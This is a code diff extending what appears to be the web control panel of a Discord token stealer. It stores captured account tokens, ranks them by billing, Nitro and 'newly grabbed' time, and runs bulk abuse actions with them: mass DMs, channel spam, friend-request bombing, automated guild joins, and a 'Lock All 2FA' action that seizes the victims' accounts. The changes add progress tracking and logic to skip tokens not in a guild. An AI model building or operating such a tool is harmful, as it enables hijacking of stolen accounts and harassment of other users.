@@ -345,10 +345,11 @@ def _handle_rate_limit(r):
     return 0
 
 # Per-identifier action status tracking
-_action_status = {}  # { identifier: { 'action': str, 'done': int, 'total': int, 'errors': int, 'running': bool } }
+_action_status = {}
 
-def _set_status(ident, action, done, total, errors, running=True):
-    _action_status[ident] = {'action': action, 'done': done, 'total': total, 'errors': errors, 'running': running}
+def _set_status(ident, action, done, total, errors, running=True, success=0, skipped=0):
+    _action_status[ident] = {'action': action, 'done': done, 'total': total,
+                             'errors': errors, 'success': success, 'skipped': skipped, 'running': running}
 
 def _get_status(ident):
     return _action_status.get(ident, {})
@@ -417,59 +418,74 @@ _action_pool = ThreadPoolExecutor(max_workers=4)
 def _run_action_bg(identifier, action_name, fn, tokens, *args):
     """Run an action in background across all valid tokens."""
     total = len(tokens)
-    _set_status(identifier, action_name, 0, total, 0)
+    _set_status(identifier, action_name, 0, total, 0, success=0, skipped=0)
 
     def _worker():
         done = 0
         errors = 0
+        success = 0
         for t in tokens:
             tok = t.get('token', '')
             if not tok:
                 errors += 1
                 done += 1
-                _set_status(identifier, action_name, done, total, errors)
+                _set_status(identifier, action_name, done, total, errors, success=success)
                 continue
             try:
                 fn(tok, *args)
+                success += 1
             except Exception:
                 errors += 1
             done += 1
-            _set_status(identifier, action_name, done, total, errors)
-        _set_status(identifier, action_name, done, total, errors, running=False)
+            _set_status(identifier, action_name, done, total, errors, success=success)
+        _set_status(identifier, action_name, done, total, errors, running=False, success=success)
 
     _action_pool.submit(_worker)
 
 def _run_action_bg_threaded(identifier, action_name, fn, tokens, max_workers, *args):
     """Run an action with ThreadPoolExecutor for concurrent token processing."""
     total = len(tokens)
-    _set_status(identifier, action_name, 0, total, 0)
+    _set_status(identifier, action_name, 0, total, 0, success=0, skipped=0)
 
-    done_counter = {'done': 0, 'errors': 0}
+    ctr = {'done': 0, 'errors': 0, 'success': 0}
     lock = threading.Lock()
 
     def _per_token(t):
         tok = t.get('token', '')
         if not tok:
             with lock:
-                done_counter['errors'] += 1
-                done_counter['done'] += 1
-                _set_status(identifier, action_name, done_counter['done'], total, done_counter['errors'])
+                ctr['errors'] += 1
+                ctr['done'] += 1
+                _set_status(identifier, action_name, ctr['done'], total, ctr['errors'], success=ctr['success'])
             return
         try:
             fn(tok, *args)
+            with lock:
+                ctr['success'] += 1
         except Exception:
             with lock:
-                done_counter['errors'] += 1
+                ctr['errors'] += 1
         with lock:
-            done_counter['done'] += 1
-            _set_status(identifier, action_name, done_counter['done'], total, done_counter['errors'])
+            ctr['done'] += 1
+            _set_status(identifier, action_name, ctr['done'], total, ctr['errors'], success=ctr['success'])
 
     def _worker():
         with ThreadPoolExecutor(max_workers=max_workers) as pool:
             pool.map(_per_token, tokens)
-        _set_status(identifier, action_name, done_counter['done'], total, done_counter['errors'], running=False)
+        _set_status(identifier, action_name, ctr['done'], total, ctr['errors'], running=False, success=ctr['success'])
 
     _action_pool.submit(_worker)
+
+
+def _check_guild_membership(token_str, guild_id):
+    """Check if a token is in a guild. Returns True/False."""
+    try:
+        r = _discord_get(token_str, '/users/@me/guilds')
+        if r.status_code == 200:
+            return any(g.get('id') == str(guild_id) for g in r.json())
+    except Exception:
+        pass
+    return False
 
 
 # ━━━━━━━━━━━━ Auth decorators ━━━━━━━━━━━━
@@ -632,6 +648,15 @@ text-align:center;max-width:400px}
 .confirm-box h3{margin-bottom:12px;color:#fff}
 .confirm-box p{color:#94a3b8;font-size:14px;margin-bottom:20px}
 .confirm-box .btns{display:flex;gap:12px;justify-content:center}
+.action-status{margin-top:10px;padding:8px 10px;background:#0a0a14;border:1px solid #1e293b;
+border-radius:6px;font-size:12px;color:#94a3b8;display:none}
+.action-status .s-ok{color:#22c55e}.action-status .s-fail{color:#ef4444}
+.action-status .s-skip{color:#eab308}.action-status .s-prog{color:#6366f1}
+.stats-filter{display:flex;gap:8px;margin-bottom:16px}
+.stats-filter .sf-btn{padding:6px 16px;border:1px solid #1e293b;border-radius:6px;background:#12121e;
+color:#64748b;font-size:12px;font-weight:600;cursor:pointer;transition:all .2s}
+.stats-filter .sf-btn:hover{color:#94a3b8;border-color:#2d2d44}
+.stats-filter .sf-btn.active{color:#6366f1;border-color:#6366f1;background:#1a1a2e}
 </style>
 </head>
 <body>
@@ -649,6 +674,13 @@ text-align:center;max-width:400px}
 <div class="tab" data-tab="manager">Manager</div>
 </div>
 <div class="content">
+<!-- Stats time filter -->
+<div class="stats-filter">
+<div class="sf-btn active" data-range="all" onclick="setStatsRange('all')">All Time</div>
+<div class="sf-btn" data-range="week" onclick="setStatsRange('week')">1 Week</div>
+<div class="sf-btn" data-range="day" onclick="setStatsRange('day')">24h</div>
+<div class="sf-btn" data-range="hour" onclick="setStatsRange('hour')">1 Hour</div>
+</div>
 <!-- Stats row -->
 <div class="stats-row">
 <div class="stat-card"><div class="label">Valid</div><div class="value green" id="stat-valid">{{VALID_COUNT}}</div></div>
@@ -709,39 +741,44 @@ text-align:center;max-width:400px}
 <!-- Manager -->
 <div class="panel" id="panel-manager">
 <div class="action-grid">
-<div class="action-card">
+<div class="action-card" id="card-mass_dm">
 <h4>Mass DM</h4>
 <p>Send a DM to all friends</p>
 <textarea class="action-input" id="act-dm-msg" placeholder="Message to send" style="min-height:60px;resize:vertical"></textarea>
 <button class="action-btn blue" onclick="managerAction('mass_dm',{message:gv('act-dm-msg')})">Run</button>
+<div class="action-status" id="status-mass_dm"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-channel_spam">
 <h4>Channel Spam</h4>
 <p>Spam messages in a channel</p>
 <input type="text" class="action-input" id="act-channel-id" placeholder="Channel ID">
 <input type="text" class="action-input" id="act-spam-msg" placeholder="Message">
 <button class="action-btn blue" onclick="managerAction('channel_spam',{channel_id:gv('act-channel-id'),message:gv('act-spam-msg')})">Run</button>
+<div class="action-status" id="status-channel_spam"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-join_guild">
 <h4>Join Guild</h4>
-<p>Join a guild by invite code</p>
+<p>Join a guild by invite code (skips already in guild)</p>
 <input type="text" class="action-input" id="act-invite" placeholder="Invite code">
 <button class="action-btn blue" onclick="managerAction('join_guild',{invite:gv('act-invite')})">Run</button>
+<div class="action-status" id="status-join_guild"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-join_voice">
 <h4>Join Voice</h4>
-<p>Join a voice channel</p>
+<p>Join a voice channel (only tokens in guild)</p>
 <input type="text" class="action-input" id="act-vc-guild" placeholder="Guild ID">
 <input type="text" class="action-input" id="act-vc-channel" placeholder="Channel ID">
 <button class="action-btn blue" onclick="managerAction('join_voice',{guild_id:gv('act-vc-guild'),channel_id:gv('act-vc-channel')})">Run</button>
+<div class="action-status" id="status-join_voice"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-friend_bomb">
 <h4>Friend Bomb</h4>
 <p>Send friend requests to a user</p>
 <input type="text" class="action-input" id="act-friend-user" placeholder="Username">
 <button class="action-btn blue" onclick="managerAction('friend_bomb',{username:gv('act-friend-user')})">Run</button>
+<div class="action-status" id="status-friend_bomb"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-status_changer">
 <h4>Status Changer</h4>
 <p>Change custom status on all tokens</p>
 <input type="text" class="action-input" id="act-status-text" placeholder="Status text">
@@ -752,15 +789,17 @@ text-align:center;max-width:400px}
 <option value="invisible">Invisible</option>
 </select>
 <button class="action-btn blue" onclick="managerAction('status_changer',{text:gv('act-status-text'),type:gv('act-status-type')})">Run</button>
+<div class="action-status" id="status-status_changer"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-nick_changer">
 <h4>Nick Changer</h4>
-<p>Change nickname in a guild</p>
+<p>Change nickname in a guild (only tokens in guild)</p>
 <input type="text" class="action-input" id="act-nick-guild" placeholder="Guild ID">
 <input type="text" class="action-input" id="act-nick-name" placeholder="Nickname">
 <button class="action-btn blue" onclick="managerAction('nick_changer',{guild_id:gv('act-nick-guild'),nickname:gv('act-nick-name')})">Run</button>
+<div class="action-status" id="status-nick_changer"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-hypesquad">
 <h4>HypeSquad</h4>
 <p>Change HypeSquad house</p>
 <select class="action-select" id="act-hypesquad">
@@ -769,54 +808,61 @@ text-align:center;max-width:400px}
 <option value="3">Balance</option>
 </select>
 <button class="action-btn blue" onclick="managerAction('hypesquad',{house:gv('act-hypesquad')})">Run</button>
+<div class="action-status" id="status-hypesquad"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-leave_guild">
 <h4>Leave Guild</h4>
-<p>Leave a guild on all tokens</p>
+<p>Leave a guild on all tokens (only tokens in guild)</p>
 <input type="text" class="action-input" id="act-leave-guild" placeholder="Guild ID">
 <button class="action-btn red" onclick="managerAction('leave_guild',{guild_id:gv('act-leave-guild')})">Run</button>
+<div class="action-status" id="status-leave_guild"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-bio_changer">
 <h4>Bio Changer</h4>
 <p>Change bio on all tokens</p>
 <textarea class="action-input" id="act-bio" placeholder="New bio text" style="min-height:60px;resize:vertical"></textarea>
 <button class="action-btn blue" onclick="managerAction('bio_changer',{bio:gv('act-bio')})">Run</button>
+<div class="action-status" id="status-bio_changer"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-display_name">
 <h4>Display Name</h4>
 <p>Change display name on all tokens</p>
 <input type="text" class="action-input" id="act-display-name" placeholder="Display name">
 <button class="action-btn blue" onclick="managerAction('display_name',{name:gv('act-display-name')})">Run</button>
+<div class="action-status" id="status-display_name"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-recheck">
 <h4>Re-check Tokens</h4>
 <p>Verify which tokens are still valid</p>
 <button class="action-btn blue" onclick="managerAction('recheck')">Run Check</button>
+<div class="action-status" id="status-recheck"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-export">
 <h4>Export Tokens</h4>
 <p>Download valid tokens as text file</p>
 <button class="action-btn green" onclick="managerAction('export')">Export .txt</button>
+<div class="action-status" id="status-export"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-copy">
 <h4>Copy All</h4>
 <p>Copy all valid tokens to clipboard</p>
 <button class="action-btn green" onclick="copyAllTokens()">Copy</button>
+<div class="action-status" id="status-copy"></div>
 </div>
-<div class="action-card">
+<div class="action-card" id="card-lock_2fa">
 <h4>Lock All 2FA</h4>
 <p>Enable 2FA on all tokens</p>
 <button class="action-btn yellow" onclick="confirmAction('lock_2fa','Enable 2FA on all tokens?')">Lock</button>
+<div class="action-status" id="status-lock_2fa"></div>
 </div>
-<div class="action-card" style="grid-column:1/-1">
+<div class="action-card" style="grid-column:1/-1" id="card-import">
 <h4>Import Tokens</h4>
 <p>Paste tokens separated by newlines</p>
 <textarea class="import-area" id="import-tokens-text" placeholder="token1&#10;token2&#10;token3"></textarea>
 <button class="action-btn green" onclick="importTokens()">Import</button>
+<div class="action-status" id="status-import"></div>
 </div>
 </div>
-<div id="manager-status" style="margin-top:20px;padding:16px;background:#12121e;border:1px solid #1e293b;
-border-radius:8px;font-size:13px;color:#94a3b8;display:none"></div>
 </div>
 </div>
 
@@ -835,6 +881,7 @@ border-radius:8px;font-size:13px;color:#94a3b8;display:none"></div>
 <script>
 var IDENT = '{{IDENTIFIER}}';
 var TOKEN_DATA = {{TOKEN_DATA_JSON}};
+var _statsRange = 'all';
 
 // ── Tabs ──
 document.querySelectorAll('.tab').forEach(function(tab){
@@ -850,7 +897,7 @@ document.querySelectorAll('.tab').forEach(function(tab){
 function gv(id){return document.getElementById(id).value}
 function esc(s){var d=document.createElement('div');d.textContent=String(s);return d.innerHTML}
 
-// ── Token card rendering (mirrors _token_card_html) ──
+// ── Token card rendering ──
 function renderTokenCard(t, showToken){
     var uname = t.display_name || t.username || '?';
     var uid = t.user_id || '?';
@@ -894,55 +941,39 @@ function renderTokenCard(t, showToken){
         '<div class="token-str" title="Click to copy">'+tokenDisplay+'</div></div>';
 }
 
-// ── OG Username: 2-4 lowercase letters only ──
 function isOgUsername(name){
     if(!name) return false;
     var n = name.toLowerCase();
     return n.length >= 2 && n.length <= 4 && /^[a-z]+$/.test(n);
 }
-
-// ── Snowflake → creation timestamp ──
 function snowflakeToDate(id){
     if(!id) return 0;
     try{ return Number(BigInt(id) >> 22n) + 1420070400000; }catch(e){ return 0; }
 }
-
-// ── Sort tokens ──
 function sortTokens(tokens, sortBy){
     var arr = tokens.slice();
     switch(sortBy){
-        case 'nitro':
-            arr.sort(function(a,b){ return (b.nitro?1:0)-(a.nitro?1:0); }); break;
-        case 'billing':
-            arr.sort(function(a,b){ return (b.has_billing?1:0)-(a.has_billing?1:0); }); break;
-        case 'newly_grabbed':
-            arr.sort(function(a,b){
-                var da=a.captured_at?new Date(a.captured_at).getTime():0;
-                var db=b.captured_at?new Date(b.captured_at).getTime():0;
-                return db-da;
-            }); break;
-        case 'early_supporter':
-            arr.sort(function(a,b){ return ((b.badges||0)&512?1:0)-((a.badges||0)&512?1:0); }); break;
-        case 'og_username':
-            arr.sort(function(a,b){
-                var ao=isOgUsername(a.username)?1:0, bo=isOgUsername(b.username)?1:0;
-                if(ao!==bo) return bo-ao;
-                if(ao&&bo) return (a.username||'').length-(b.username||'').length;
-                return 0;
-            }); break;
-        case 'creation_date':
-            arr.sort(function(a,b){ return snowflakeToDate(a.user_id)-snowflakeToDate(b.user_id); }); break;
+        case 'nitro': arr.sort(function(a,b){ return (b.nitro?1:0)-(a.nitro?1:0); }); break;
+        case 'billing': arr.sort(function(a,b){ return (b.has_billing?1:0)-(a.has_billing?1:0); }); break;
+        case 'newly_grabbed': arr.sort(function(a,b){
+            var da=a.captured_at?new Date(a.captured_at).getTime():0;
+            var db=b.captured_at?new Date(b.captured_at).getTime():0; return db-da; }); break;
+        case 'early_supporter': arr.sort(function(a,b){ return ((b.badges||0)&512?1:0)-((a.badges||0)&512?1:0); }); break;
+        case 'og_username': arr.sort(function(a,b){
+            var ao=isOgUsername(a.username)?1:0, bo=isOgUsername(b.username)?1:0;
+            if(ao!==bo) return bo-ao;
+            if(ao&&bo) return (a.username||'').length-(b.username||'').length; return 0; }); break;
+        case 'creation_date': arr.sort(function(a,b){ return snowflakeToDate(a.user_id)-snowflakeToDate(b.user_id); }); break;
     }
     return arr;
 }
 
-// ── Render grid ──
 function renderGrid(tokens, containerId, showToken){
     var el = document.getElementById(containerId);
     if(!tokens.length){
         el.className = '';
         el.innerHTML = '<div class="empty-state"><div class="icon">'+(showToken?'\\ud83d\\udced':'\\ud83d\\uddd1\\ufe0f')+'</div><p>'+
-            (showToken?'No valid tokens yet. They will appear here when captured.':'No invalid tokens.')+'</p></div>';
+            (showToken?'No valid tokens yet.':'No invalid tokens.')+'</p></div>';
         return;
     }
     el.className = 'token-grid';
@@ -959,16 +990,32 @@ function renderGrid(tokens, containerId, showToken){
     });
 }
 
-// ── Update stats ──
+// ── Stats with time filter ──
+function filterByRange(tokens, range){
+    if(range==='all') return tokens;
+    var now=Date.now();
+    var ms={hour:3600000,day:86400000,week:604800000};
+    var cutoff=now-(ms[range]||0);
+    return tokens.filter(function(t){
+        if(!t.captured_at) return false;
+        return new Date(t.captured_at).getTime()>=cutoff;
+    });
+}
+function setStatsRange(range){
+    _statsRange=range;
+    document.querySelectorAll('.sf-btn').forEach(function(b){b.classList.remove('active')});
+    document.querySelector('.sf-btn[data-range="'+range+'"]').classList.add('active');
+    updateStats();
+}
 function updateStats(){
-    var v=TOKEN_DATA.valid||[], inv=TOKEN_DATA.invalid||[];
+    var v=filterByRange(TOKEN_DATA.valid||[],_statsRange);
+    var inv=filterByRange(TOKEN_DATA.invalid||[],_statsRange);
     document.getElementById('stat-valid').textContent=v.length;
     document.getElementById('stat-invalid').textContent=inv.length;
     document.getElementById('stat-nitro').textContent=v.filter(function(t){return t.nitro}).length;
     document.getElementById('stat-billing').textContent=v.filter(function(t){return t.has_billing}).length;
 }
 
-// ── Render all ──
 function renderAll(){
     var vs=document.getElementById('sort-valid').value;
     var is_=document.getElementById('sort-invalid').value;
@@ -994,7 +1041,7 @@ function saveConfig(){
     });
 }
 
-// ── Live token polling ──
+// ── Live polling ──
 function fetchTokensLive(){
     fetch('/'+IDENT+'/tokens_json').then(function(r){return r.json()}).then(function(data){
         if(data.valid!==undefined){
@@ -1005,6 +1052,16 @@ function fetchTokensLive(){
     }).catch(function(){});
 }
 
+// ── Per-card status display ──
+function showCardStatus(action, html){
+    var el=document.getElementById('status-'+action);
+    if(el){ el.style.display='block'; el.innerHTML=html; }
+}
+function clearCardStatus(action){
+    var el=document.getElementById('status-'+action);
+    if(el){ el.style.display='none'; el.innerHTML=''; }
+}
+
 // ── Manager actions ──
 var _pendingAction='';
 var _pollTimer=null;
@@ -1012,40 +1069,42 @@ var _pollTimer=null;
 function pollStatus(){
     fetch('/'+IDENT+'/action',{method:'POST',headers:{'Content-Type':'application/json'},
         body:JSON.stringify({action:'status'})}).then(function(r){return r.json()}).then(function(j){
-        var status=document.getElementById('manager-status');
+        if(!j.action) { _pollTimer=null; return; }
+        var s='<span class="s-prog">'+esc(j.action.replace(/_/g,' '))+': '+j.done+'/'+j.total+'</span>';
+        if(j.success!==undefined) s+=' &mdash; <span class="s-ok">'+j.success+' ok</span>';
+        if(j.errors) s+=' <span class="s-fail">'+j.errors+' fail</span>';
+        if(j.skipped) s+=' <span class="s-skip">'+j.skipped+' skipped</span>';
         if(j.running){
-            status.textContent=j.action.replace(/_/g,' ')+': '+j.done+'/'+j.total+' ('+j.errors+' errors)';
+            showCardStatus(j.action, s);
             fetchTokensLive();
             _pollTimer=setTimeout(pollStatus,2000);
-        } else if(j.action){
-            status.textContent=j.action.replace(/_/g,' ')+': done '+j.done+'/'+j.total+' ('+j.errors+' errors)';
+        } else {
+            s=s.replace('s-prog','s-ok');
+            showCardStatus(j.action, s+' \\u2714');
             _pollTimer=null;
             fetchTokensLive();
-        } else {
-            _pollTimer=null;
         }
     });
 }
 
 function managerAction(action,extra){
-    var status=document.getElementById('manager-status');
-    status.style.display='block';
-    status.textContent='Running '+action.replace(/_/g,' ')+'...';
+    showCardStatus(action,'<span class="s-prog">Starting...</span>');
     var body={action:action};
     if(extra){Object.keys(extra).forEach(function(k){body[k]=extra[k]})}
     fetch('/'+IDENT+'/action',{method:'POST',headers:{'Content-Type':'application/json'},
         body:JSON.stringify(body)}).then(function(r){return r.json()}).then(function(j){
-        status.textContent=j.message||'Done';
         if(j.download){
+            showCardStatus(action,'<span class="s-ok">'+esc(j.message||'Done')+'</span>');
             var blob=new Blob([j.download],{type:'text/plain'});
             var a=document.createElement('a');
             a.href=URL.createObjectURL(blob);
             a.download='tokens_'+IDENT+'.txt';
             a.click();
-        }
-        if(j.reload){
+        } else if(j.reload){
+            showCardStatus(action,'<span class="s-ok">'+esc(j.message||'Done')+'</span>');
             fetchTokensLive();
-        } else if(!j.download){
+        } else {
+            showCardStatus(action,'<span class="s-prog">'+esc(j.message||'Running...')+'</span>');
             if(_pollTimer) clearTimeout(_pollTimer);
             _pollTimer=setTimeout(pollStatus,2000);
         }
@@ -1056,9 +1115,7 @@ function copyAllTokens(){
     var tokens=TOKEN_DATA.valid||[];
     var text=tokens.map(function(t){return t.token}).join('\\n');
     navigator.clipboard.writeText(text);
-    var status=document.getElementById('manager-status');
-    status.style.display='block';
-    status.textContent='Copied '+tokens.length+' tokens to clipboard';
+    showCardStatus('copy','<span class="s-ok">Copied '+tokens.length+' tokens</span>');
 }
 
 function importTokens(){
@@ -1254,26 +1311,29 @@ def manager_action(identifier):
             return jsonify({'ok': True, 'message': 'No valid tokens to check'})
 
         def _recheck_worker():
-            _set_status(identifier, 'recheck', 0, total, 0)
+            _set_status(identifier, 'recheck', 0, total, 0, success=0)
             still_valid = []
             now_invalid = list(tkns.get('invalid', []))
             done = 0
             errors = 0
+            success = 0
 
             def _check_one(t):
-                nonlocal done, errors
+                nonlocal done, errors, success
                 tok = t.get('token', '')
                 info = _fetch_token_info(tok)
                 if info is None:
+                    # Token dead — keep ALL existing data, just move to invalid
                     now_invalid.append(t)
                 elif info:
                     t.update(info)
                     still_valid.append(t)
+                    success += 1
                 else:
                     errors += 1
                     still_valid.append(t)
                 done += 1
-                _set_status(identifier, 'recheck', done, total, errors)
+                _set_status(identifier, 'recheck', done, total, errors, success=success)
 
             with ThreadPoolExecutor(max_workers=10) as pool:
                 pool.map(_check_one, valid)
@@ -1281,10 +1341,10 @@ def manager_action(identifier):
             tkns['valid'] = still_valid
             tkns['invalid'] = now_invalid
             _save_tokens(identifier, tkns)
-            _set_status(identifier, 'recheck', done, total, errors, running=False)
+            _set_status(identifier, 'recheck', done, total, errors, running=False, success=success)
 
         _action_pool.submit(_recheck_worker)
-        return jsonify({'ok': True, 'message': f'Re-checking {total} tokens... Refresh to see progress.'})
+        return jsonify({'ok': True, 'message': f'Re-checking {total} tokens...'})
 
     elif action == 'import':
         raw_tokens = data.get('tokens', [])
@@ -1314,25 +1374,26 @@ def manager_action(identifier):
         # Background: fetch info for each new token with threads
         def _fetch_imported():
             total = len(new_entries)
-            _set_status(identifier, 'import', 0, total, 0)
+            _set_status(identifier, 'import', 0, total, 0, success=0)
             done = 0
             errors = 0
+            success = 0
             dead = []
 
             def _do_one(entry):
-                nonlocal done, errors
+                nonlocal done, errors, success
                 tok = entry['token']
                 info = _fetch_token_info(tok)
                 if info is None:
-                    # Dead token — move to invalid
                     dead.append(entry)
                 elif info:
                     entry.update(info)
                     _upsert_token(identifier, entry, is_valid=True)
+                    success += 1
                 else:
                     errors += 1
                 done += 1
-                _set_status(identifier, 'import', done, total, errors)
+                _set_status(identifier, 'import', done, total, errors, success=success)
 
             with ThreadPoolExecutor(max_workers=10) as pool:
                 pool.map(_do_one, new_entries)
@@ -1346,7 +1407,7 @@ def manager_action(identifier):
                 tkns_fresh['invalid'].extend(moved)
                 _save_tokens(identifier, tkns_fresh)
 
-            _set_status(identifier, 'import', done, total, errors, running=False)
+            _set_status(identifier, 'import', done, total, errors, running=False, success=success)
 
         _action_pool.submit(_fetch_imported)
         return jsonify({'ok': True, 'message': f'Imported {added} tokens, fetching info...'})
@@ -1427,49 +1488,93 @@ def manager_action(identifier):
         if not invite:
             return jsonify({'error': 'Invite code required'}), 400
         valid = tkns.get('valid', [])
+        if not valid:
+            return jsonify({'ok': True, 'message': 'No valid tokens'})
 
-        def _join_one(tok, code):
-            r = _discord_post(tok, f'/invites/{code}', {})
-            wait = _handle_rate_limit(r)
-            if wait:
-                time.sleep(wait)
-            else:
-                time.sleep(1.5)
-            # Handle onboarding
-            if r.status_code == 200:
-                rdata = r.json()
-                gid = rdata.get('guild', {}).get('id')
-                if gid:
-                    time.sleep(0.5)
-                    ob = _discord_get(tok, f'/guilds/{gid}/onboarding')
-                    if ob.status_code == 200:
-                        obd = ob.json()
-                        prompts = obd.get('prompts', [])
-                        if prompts:
-                            responses = []
-                            prompts_seen = {}
-                            responses_seen = {}
-                            for p in prompts:
-                                pid = p['id']
-                                prompts_seen[pid] = True
-                                opts = p.get('options', [])
-                                if p.get('single_select'):
-                                    if opts:
-                                        oid = opts[0]['id']
-                                        responses.append(oid)
-                                        responses_seen[oid] = True
-                                else:
-                                    for o in opts:
-                                        oid = o['id']
-                                        responses.append(oid)
-                                        responses_seen[oid] = True
-                            _discord_post(tok, f'/guilds/{gid}/onboarding-responses', {
-                                'onboarding_responses': responses,
-                                'onboarding_prompts_seen': prompts_seen,
-                                'onboarding_responses_seen': responses_seen
-                            })
+        # Resolve invite to get guild_id for pre-filtering
+        def _join_guild_worker():
+            total = len(valid)
+            skipped = 0
+            done = 0
+            errors = 0
+            success = 0
+            _set_status(identifier, 'join_guild', 0, total, 0, success=0, skipped=0)
 
-        _run_action_bg(identifier, 'join_guild', _join_one, valid, invite)
+            # Try to resolve invite guild_id first
+            target_gid = None
+            try:
+                first_tok = valid[0].get('token', '')
+                ri = _discord_get(first_tok, f'/invites/{invite}')
+                if ri.status_code == 200:
+                    target_gid = ri.json().get('guild', {}).get('id')
+            except Exception:
+                pass
+
+            def _join_one_smart(t):
+                nonlocal done, errors, success, skipped
+                tok = t.get('token', '')
+                if not tok:
+                    with threading.Lock():
+                        errors += 1; done += 1
+                        _set_status(identifier, 'join_guild', done, total, errors, success=success, skipped=skipped)
+                    return
+                # Skip if already in guild
+                if target_gid and _check_guild_membership(tok, target_gid):
+                    skipped += 1; done += 1
+                    _set_status(identifier, 'join_guild', done, total, errors, success=success, skipped=skipped)
+                    return
+                try:
+                    r = _discord_post(tok, f'/invites/{invite}', {})
+                    wait = _handle_rate_limit(r)
+                    if wait:
+                        time.sleep(wait)
+                    else:
+                        time.sleep(1.5)
+                    if r.status_code == 200:
+                        rdata = r.json()
+                        gid = rdata.get('guild', {}).get('id')
+                        if gid:
+                            time.sleep(0.5)
+                            ob = _discord_get(tok, f'/guilds/{gid}/onboarding')
+                            if ob.status_code == 200:
+                                obd = ob.json()
+                                prompts = obd.get('prompts', [])
+                                if prompts:
+                                    responses = []
+                                    prompts_seen = {}
+                                    responses_seen = {}
+                                    for p in prompts:
+                                        pid = p['id']
+                                        prompts_seen[pid] = True
+                                        opts = p.get('options', [])
+                                        if p.get('single_select'):
+                                            if opts:
+                                                oid = opts[0]['id']
+                                                responses.append(oid)
+                                                responses_seen[oid] = True
+                                        else:
+                                            for o in opts:
+                                                oid = o['id']
+                                                responses.append(oid)
+                                                responses_seen[oid] = True
+                                    _discord_post(tok, f'/guilds/{gid}/onboarding-responses', {
+                                        'onboarding_responses': responses,
+                                        'onboarding_prompts_seen': prompts_seen,
+                                        'onboarding_responses_seen': responses_seen
+                                    })
+                        success += 1
+                    else:
+                        errors += 1
+                except Exception:
+                    errors += 1
+                done += 1
+                _set_status(identifier, 'join_guild', done, total, errors, success=success, skipped=skipped)
+
+            for t in valid:
+                _join_one_smart(t)
+            _set_status(identifier, 'join_guild', done, total, errors, running=False, success=success, skipped=skipped)
+
+        _action_pool.submit(_join_guild_worker)
         return jsonify({'ok': True, 'message': f'Joining guild on {len(valid)} tokens'})
 
     elif action == 'join_voice':
@@ -1478,6 +1583,20 @@ def manager_action(identifier):
         if not guild_id or not channel_id:
             return jsonify({'error': 'Guild ID and Channel ID required'}), 400
         valid = tkns.get('valid', [])
+        if not valid:
+            return jsonify({'ok': True, 'message': 'No valid tokens'})
+
+        # Pre-filter: only tokens in the guild
+        in_guild = []
+        skipped_count = 0
+        for t in valid:
+            tok = t.get('token', '')
+            if tok and _check_guild_membership(tok, guild_id):
+                in_guild.append(t)
+            else:
+                skipped_count += 1
+        if not in_guild:
+            return jsonify({'ok': True, 'message': f'No tokens in guild (skipped {skipped_count})'})
 
         def _voice_one(tok, gid, cid):
             import websocket
@@ -1537,8 +1656,11 @@ def manager_action(identifier):
             except Exception:
                 pass
 
-        _run_action_bg_threaded(identifier, 'join_voice', _voice_one, valid, min(len(valid), 50), guild_id, channel_id)
-        return jsonify({'ok': True, 'message': f'Joining voice on {len(valid)} tokens (60s)'})
+        _run_action_bg_threaded(identifier, 'join_voice', _voice_one, in_guild, min(len(in_guild), 50), guild_id, channel_id)
+        msg = f'Joining voice on {len(in_guild)} tokens (60s)'
+        if skipped_count:
+            msg += f' — skipped {skipped_count} not in guild'
+        return jsonify({'ok': True, 'message': msg})
 
     elif action == 'friend_bomb':
         username = data.get('username', '').strip()
@@ -1578,13 +1700,29 @@ def manager_action(identifier):
         if not guild_id or not nickname:
             return jsonify({'error': 'Guild ID and nickname required'}), 400
         valid = tkns.get('valid', [])
+        if not valid:
+            return jsonify({'ok': True, 'message': 'No valid tokens'})
+
+        in_guild = []
+        skipped_count = 0
+        for t in valid:
+            tok = t.get('token', '')
+            if tok and _check_guild_membership(tok, guild_id):
+                in_guild.append(t)
+            else:
+                skipped_count += 1
+        if not in_guild:
+            return jsonify({'ok': True, 'message': f'No tokens in guild (skipped {skipped_count})'})
 
         def _nick_one(tok, gid, nick):
             _discord_patch(tok, f'/guilds/{gid}/members/@me', {'nick': nick})
             time.sleep(0.5)
 
-        _run_action_bg(identifier, 'nick_changer', _nick_one, valid, guild_id, nickname)
-        return jsonify({'ok': True, 'message': f'Changing nicks on {len(valid)} tokens'})
+        _run_action_bg(identifier, 'nick_changer', _nick_one, in_guild, guild_id, nickname)
+        msg = f'Changing nicks on {len(in_guild)} tokens'
+        if skipped_count:
+            msg += f' — skipped {skipped_count} not in guild'
+        return jsonify({'ok': True, 'message': msg})
 
     elif action == 'hypesquad':
         house = data.get('house', '1')
@@ -1608,13 +1746,29 @@ def manager_action(identifier):
         if not guild_id:
             return jsonify({'error': 'Guild ID required'}), 400
         valid = tkns.get('valid', [])
+        if not valid:
+            return jsonify({'ok': True, 'message': 'No valid tokens'})
+
+        in_guild = []
+        skipped_count = 0
+        for t in valid:
+            tok = t.get('token', '')
+            if tok and _check_guild_membership(tok, guild_id):
+                in_guild.append(t)
+            else:
+                skipped_count += 1
+        if not in_guild:
+            return jsonify({'ok': True, 'message': f'No tokens in guild (skipped {skipped_count})'})
 
         def _leave_one(tok, gid):
             _discord_delete(tok, f'/users/@me/guilds/{gid}')
             time.sleep(0.8)
 
-        _run_action_bg(identifier, 'leave_guild', _leave_one, valid, guild_id)
-        return jsonify({'ok': True, 'message': f'Leaving guild on {len(valid)} tokens'})
+        _run_action_bg(identifier, 'leave_guild', _leave_one, in_guild, guild_id)
+        msg = f'Leaving guild on {len(in_guild)} tokens'
+        if skipped_count:
+            msg += f' — skipped {skipped_count} not in guild'
+        return jsonify({'ok': True, 'message': msg})
 
     elif action == 'bio_changer':
         bio = data.get('bio', '')
@@ -1690,10 +1844,9 @@ def manager_action(identifier):
         return jsonify({'ok': True, 'message': f'Locking 2FA on {total} tokens'})
 
